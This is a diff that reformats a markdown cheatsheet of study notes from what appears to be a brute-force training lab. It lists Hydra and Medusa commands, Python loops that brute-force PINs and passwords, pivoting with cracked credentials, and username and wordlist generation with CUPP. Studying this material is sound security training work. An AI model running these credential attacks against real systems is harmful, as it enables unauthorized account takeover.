@@ -36,8 +36,9 @@ Brute forcing is trial-and-error credential guessing against an authentication m
 ## Tools & Commands
 Official module cheatsheet plus commands demonstrated across all sections:
 
-```
 ### Hydra
+
+```
 hydra [-l LOGIN | -L FILE] [-p PASS | -P FILE] [-t TASKS] [-f] [-s PORT] [-v|-V] [-C FILE] MODULE [service://server[:PORT]/OPT]
 hydra -l admin -P /path/to/password_list.txt ftp://192.168.1.100                    # FTP brute force
 hydra -l root -P /path/to/password_list.txt ssh://192.168.1.100                     # SSH brute force
@@ -49,8 +50,11 @@ hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USE
 hydra -l administrator -x 6:8:abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 192.168.1.100 rdp   # pure brute force, no wordlist (-x min:max:charset)
 hydra -l basic-auth-user -P 2023-200_most_used_passwords.txt 127.0.0.1 http-get / -s 81   # Basic Auth on non-default port
 hydra -L top-usernames-shortlist.txt -P 2023-200_most_used_passwords.txt -f IP -s 5000 http-post-form "/:username=^USER^&password=^PASS^:F=Invalid credentials"   # full login-form attack
+```
 
 ### Medusa
+
+```
 medusa [-h host | -H file] [-u username | -U file] [-p password | -P file] -M module [-m "MODULE_OPTION"] [-t TASKS] [-f|-F] [-n PORT] [-v LEVEL]
 medusa -h 192.168.1.100 -u admin -P passwords.txt -M ssh                            # SSH brute force
 medusa -H targets.txt -U usernames.txt -P passwords.txt -M ftp -t 5                 # multi-host, FTP, 5 parallel threads
@@ -59,25 +63,37 @@ medusa -H web_servers.txt -U usernames.txt -P passwords.txt -M http -m GET      
 medusa -h 192.168.1.100 -u admin -P passwords.txt -M ssh -f                         # stop after first valid SSH login found (current host)
 medusa -h 10.0.0.5 -U usernames.txt -e ns -M service_name                           # check empty (n) + username-as-password (s) quickly
 medusa -M http -m "POST /login.php HTTP/1.1\r\nContent-Length: 30\r\nContent-Type: application/x-www-form-urlencoded\r\n\r\nusername=^USER^&password=^PASS^"   # raw HTTP module option
+```
 
 ### Pivoting after a brute-force win (inside an SSH/other session)
+
+```
 netstat -tulpn | grep LISTEN                                 # find other locally-listening services
 nmap localhost                                                # confirm what service is running on a discovered port
 ftp ftp://ftpuser:<PASSWORD>@localhost                        # connect with cracked FTP creds; then `get flag.txt`
+```
 
 ### Custom PIN/4-digit brute force (hand-rolled Python example)
+
+```
 for pin in range(10000):
     formatted_pin = f"{pin:04d}"
     response = requests.get(f"http://{ip}:{port}/pin?pin={formatted_pin}")
     if response.ok and 'flag' in response.json(): break
+```
 
 ### Dictionary attack (hand-rolled Python example)
+
+```
 passwords = requests.get("https://.../500-worst-passwords.txt").text.splitlines()
 for password in passwords:
     response = requests.post(f"http://{ip}:{port}/dictionary", data={'password': password})
     if response.ok and 'flag' in response.json(): break
+```
 
 ### Username generation (Username Anarchy)
+
+```
 sudo apt install ruby -y && git clone https://github.com/urbanadventurer/username-anarchy.git
 ./username-anarchy -l                                       # list available format plugins
 ./username-anarchy Jane Smith > jane_smith_usernames.txt    # generate likely username formats for a name
@@ -86,14 +102,20 @@ username-anarchy -a --country us                             # auto-generate usi
 username-anarchy -f format1,format2                           # use specific format plugins only
 username-anarchy -@ example.com                               # append @example.com suffix
 username-anarchy --case-insensitive                           # lowercase output
+```
 
 ### Custom password wordlist generation (CUPP)
+
+```
 sudo apt install cupp -y
 cupp -i                                                     # interactive mode, build from OSINT about a target
 cupp -w profiles.txt                                        # generate from a predefined profile file
 cupp -l                                                      # download popular lists (e.g. rockyou.txt)
+```
 
 ### Password-policy-aware wordlist filtering (grep)
+
+```
 grep -E '^.{8,}$' wordlist.txt                               # minimum length 8
 grep -E '[A-Z]' wordlist.txt                                 # must contain an uppercase letter
 grep -E '[a-z]' wordlist.txt                                 # must contain a lowercase letter
